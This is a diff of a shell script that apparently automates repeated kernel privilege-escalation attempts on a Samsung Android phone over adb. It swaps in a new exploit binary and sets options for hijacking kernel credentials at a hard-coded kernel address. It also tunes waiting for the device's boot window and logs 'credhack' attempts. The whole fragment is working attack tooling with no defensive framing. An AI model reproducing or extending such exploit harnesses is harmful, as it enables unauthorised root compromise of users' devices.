@@ -4,10 +4,10 @@
 cd "$(dirname "$0")/../.." || exit 1
 MAX=${1:-200}; DEV=192.168.31.142:5555
 MINUP=${MINUP:-130}   # ★A611b: 三星经验——开机 <120s 时写窗口关闭(ret=0)，必须等够 boot quiet window
-BIN=tmp/root/bin/glf.p120; EXP=a734e988706b26c1771360b26217cdc2
+BIN=tmp/root/bin/glf.p121; EXP=42ce65e9ea00f68fd3d91bd87f27f263
 LOG=tmp/root/credhack_attempts.log
-BASE="$(grep -oP 'ENVS="\K[^"]+' tmp/root/stage7.sh | tr ' ' '\n' | grep -vE '^G12_(T2_DELAY|CREDHIJACK|OWNER_TASK)' | tr '\n' ' ')"
-E="$BASE G12_T2_DELAY=500 G12_CREDHACK=0xffffff800a4e50d0 G12_CRED_REAL=1 G12_MMAP_EV=1"
+BASE="$(grep -oP 'ENVS="\K[^"]+' tmp/root/stage7.sh | tr ' ' '\n' | grep -vE '^G12_(T2_DELAY|CREDHIJACK|OWNER_TASK|LM_WAITER)' | tr '\n' ' ')"
+E="$BASE G12_T2_DELAY=500 G12_CREDHACK=0xffffff800a4e50d0 G12_LM_FAKE=1 G12_TREE_ROOT=1 G12_CRED_REAL=1 G12_MMAP_EV=1"
 wait_dev() { local i U; for i in $(seq 1 60); do adb connect $DEV >/dev/null 2>&1
   U=$(timeout 6 adb -s $DEV shell 'cut -d. -f1 /proc/uptime' 2>/dev/null|tr -d '\r')
   [ -n "$U" ] && [ "$U" -gt ${MINUP:-130} ] 2>/dev/null && { echo "up=$U"; return 0; }; sleep 15; done; return 1; }
